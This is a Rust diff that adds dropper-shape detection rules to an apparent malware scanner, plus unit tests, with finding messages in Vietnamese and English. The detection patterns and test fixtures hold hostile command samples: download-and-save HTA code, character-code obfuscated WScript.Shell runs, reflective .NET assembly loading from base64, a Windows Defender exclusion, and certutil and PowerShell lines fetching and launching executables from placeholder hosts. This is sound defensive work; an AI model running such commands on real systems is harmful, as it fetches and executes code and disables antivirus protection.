@@ -122,6 +122,89 @@ pub fn script_findings(name: &str, bytes: &[u8]) -> Vec<Finding> {
     out
 }
 
+/// Checks that do not need a "runs something" word: what the 22/12 measurement showed slipping
+/// past `script_findings` (docs/detection). Each is one shape a dropper has and an admin script or
+/// installer does not.
+pub fn script_shape_findings(name: &str, bytes: &[u8]) -> Vec<Finding> {
+    let ext = ext_of(name);
+    if !SCRIPT_EXT.contains(&ext.as_str()) {
+        return Vec::new();
+    }
+    let head = &bytes[..bytes.len().min(2 * 1024 * 1024)];
+    let text = decode_text(head).to_ascii_lowercase();
+    let library = text.matches("function ").count() + text.matches("\nsub ").count() + text.matches("\nprivate sub ").count() >= 10
+        || bytes.len() > 1024 * 1024;
+    let has = |k: &str| text.contains(k);
+    let any = |ks: &[&str]| ks.iter().any(|k| text.contains(k));
+    let wsh = matches!(ext.as_str(), "js" | "jse" | "vbs" | "vbe" | "wsf" | "wsh" | "hta");
+    let mut out = Vec::new();
+
+    // Fetches a file over HTTP and writes it to disk: the job of a downloader, whatever runs it later.
+    let http = any(&["msxml2.xmlhttp", "msxml2.serverxmlhttp", "winhttp.winhttprequest", "microsoft.xmlhttp"]);
+    let writes = (has("adodb.stream") && has("savetofile")) || (any(&["createtextfile", "opentextfile"]) && any(&["responsetext", "responsebody"]));
+    if wsh && http && writes && has_web_address(&text) && !library {
+        out.push(finding(
+            "builtin.script_download_save",
+            "script",
+            "Script tải tệp từ Internet về máy: cách mã độc tải phần chính của nó.",
+            "The script downloads a file from the internet onto the computer: how malware fetches its main part.",
+        ));
+    }
+
+    // Windows Script Host code assembled from character codes or one huge string before it runs.
+    let host_objects = any(&["activexobject", "getobject(", "wscript.", "createobject("]);
+    let decodes = text.matches("fromcharcode").count() >= 5
+        || text.matches("chr(").count() + text.matches("chrw(").count() >= 20
+        || text.matches("\\x").count() + text.matches("\\u00").count() >= 50;
+    let evals = any(&["eval(", "execute(", "execute ", "executeglobal", "new function(", "[\"eval\"]", ".run(", ".exec("]);
+    let longest = text.split(|c: char| c.is_whitespace() || matches!(c, '"' | '\'' | ';' | '(' | ')' | ',')).map(str::len).max().unwrap_or(0);
+    if wsh && host_objects && ((decodes && evals) || (longest >= 5_000 && evals)) && out.is_empty() {
+        out.push(finding(
+            "builtin.script_hidden_host_code",
+            "script",
+            "Script của Windows Script Host ghép mã từ ký tự rồi chạy: cách giấu mã độc khỏi trình kiểm tra.",
+            "A Windows Script Host script builds its code from character codes and runs it: a way to hide malware from scanners.",
+        ));
+    }
+
+    // PowerShell loading a .NET program from bytes it decoded or downloaded, never from a file.
+    let loads = any(&["reflection.assembly]::load", "assembly]::load(", "[system.reflection.assembly]::load", "::load([convert]"]);
+    if loads && any(&["frombase64string", "downloaddata", "net.webclient", "invoke-webrequest", "readallbytes"]) {
+        out.push(finding(
+            "builtin.script_memory_load",
+            "script",
+            "Script nạp một chương trình thẳng vào bộ nhớ, không qua tệp: cách mã độc né phần mềm diệt virus.",
+            "The script loads a program straight into memory, never as a file: how malware avoids antivirus.",
+        ));
+    }
+
+    // Telling Windows Defender to look away from a folder or a process.
+    if has("add-mppreference") && any(&["-exclusionpath", "-exclusionprocess", "-exclusionextension"]) {
+        out.push(finding(
+            "builtin.script_defender_exclusion",
+            "script",
+            "Script tắt kiểm tra của Windows Defender cho một thư mục hoặc chương trình: dấu hiệu mã độc chuẩn bị cài.",
+            "The script tells Windows Defender to skip a folder or program: malware preparing to install.",
+        ));
+    }
+
+    // Batch files that start hidden or encoded PowerShell, or abuse certutil and mshta to fetch code.
+    if matches!(ext.as_str(), "bat" | "cmd") && !library {
+        let hidden_ps = has("powershell") && any(&[" -enc ", " -encodedcommand ", " -e ", "-w hidden", "-windowstyle hidden", "-win hidden"]);
+        let certutil = has("certutil") && any(&["-decode", "-urlcache", "-decodehex"]);
+        let mshta = has("mshta") && (has_web_address(&text) || has("vbscript:") || has("javascript:"));
+        if hidden_ps || certutil || mshta {
+            out.push(finding(
+                "builtin.script_batch_launcher",
+                "script",
+                "Tệp lệnh chạy PowerShell ẩn, hoặc dùng certutil/mshta để lấy mã: cách mã độc khởi động.",
+                "The batch file starts hidden PowerShell, or uses certutil or mshta to fetch code: how malware starts.",
+            ));
+        }
+    }
+    out
+}
+
 /// What separates a dropper from an installer script: it runs what it fetched without saving it
 /// (IEX / eval of the response), fetches from a bare IP address, fetches a program file directly,
 /// or drops into a temp or public folder and starts it there, or hides its window.
@@ -392,6 +475,47 @@ pub(crate) mod tests {
         // The same short shape fetching from a bare IP address is a dropper.
         let ip = b"Invoke-WebRequest http://203.0.113.9/r -OutFile r.exe; Start-Process r.exe";
         assert_eq!(rules(script_findings("r.ps1", ip)), ["builtin.script_download_run"]);
+    }
+
+    fn shape_rules(name: &str, text: &str) -> Vec<String> {
+        rules(script_shape_findings(name, text.as_bytes()))
+    }
+
+    #[test]
+    fn downloaders_that_save_what_they_fetch() {
+        let hta = r#"<script language="VBScript">Set x = CreateObject("MSXML2.XMLHTTP") : x.Open "GET", "https://cdn.example.invalid/a.txt", False : x.Send
+Set s = CreateObject("ADODB.Stream") : s.Open : s.Type = 1 : s.Write x.ResponseBody : s.SaveToFile "C:\Users\Public\a.txt", 2</script>"#;
+        assert_eq!(shape_rules("thong-bao.hta", hta), ["builtin.script_download_save"]);
+        // The same words in a PowerShell module or a text file are not a WSH downloader.
+        assert!(shape_rules("notes.txt", hta).is_empty());
+    }
+
+    #[test]
+    fn host_scripts_that_build_their_code() {
+        let js = "var w = new ActiveXObject('WScript.Shell'); var c = String.fromCharCode(112,111) + String.fromCharCode(119) + String.fromCharCode(101) + String.fromCharCode(114) + String.fromCharCode(115); w.Run(c, 0);";
+        assert_eq!(shape_rules("invoice.js", js), ["builtin.script_hidden_host_code"]);
+        let vbs = format!("Set o = CreateObject(\"WScript.Shell\")\nExecute {}", (0..25).map(|i| format!("Chr({})", 65 + i)).collect::<Vec<_>>().join(" & "));
+        assert_eq!(shape_rules("a.vbs", &vbs), ["builtin.script_hidden_host_code"]);
+        // Web JavaScript with character codes but no Windows Script Host objects.
+        let web = "var s = String.fromCharCode(1)+String.fromCharCode(2)+String.fromCharCode(3)+String.fromCharCode(4)+String.fromCharCode(5); eval(s);";
+        assert!(shape_rules("lib.js", web).is_empty());
+    }
+
+    #[test]
+    fn powershell_memory_loads_and_defender_exclusions() {
+        let ps = "$b = [Convert]::FromBase64String($d); [System.Reflection.Assembly]::Load($b).EntryPoint.Invoke($null, $null)";
+        assert_eq!(shape_rules("a.ps1", ps), ["builtin.script_memory_load"]);
+        let ex = "Add-MpPreference -ExclusionPath $env:APPDATA";
+        assert_eq!(shape_rules("setup.ps1", ex), ["builtin.script_defender_exclusion"]);
+        assert!(shape_rules("a.ps1", "Get-MpPreference | Select ExclusionPath").is_empty());
+    }
+
+    #[test]
+    fn batch_launchers() {
+        assert_eq!(shape_rules("run.bat", "@echo off\r\npowershell -w hidden -c \"iwr x\""), ["builtin.script_batch_launcher"]);
+        assert_eq!(shape_rules("a.cmd", "certutil -urlcache -split -f http://x.invalid/a a.exe"), ["builtin.script_batch_launcher"]);
+        assert_eq!(shape_rules("a.bat", "mshta vbscript:Execute(\"x\")"), ["builtin.script_batch_launcher"]);
+        assert!(shape_rules("build.bat", "@echo off\r\npowershell -NoProfile -File build.ps1\r\ncertutil -hashfile out.zip SHA256").is_empty());
     }
 
     #[test]
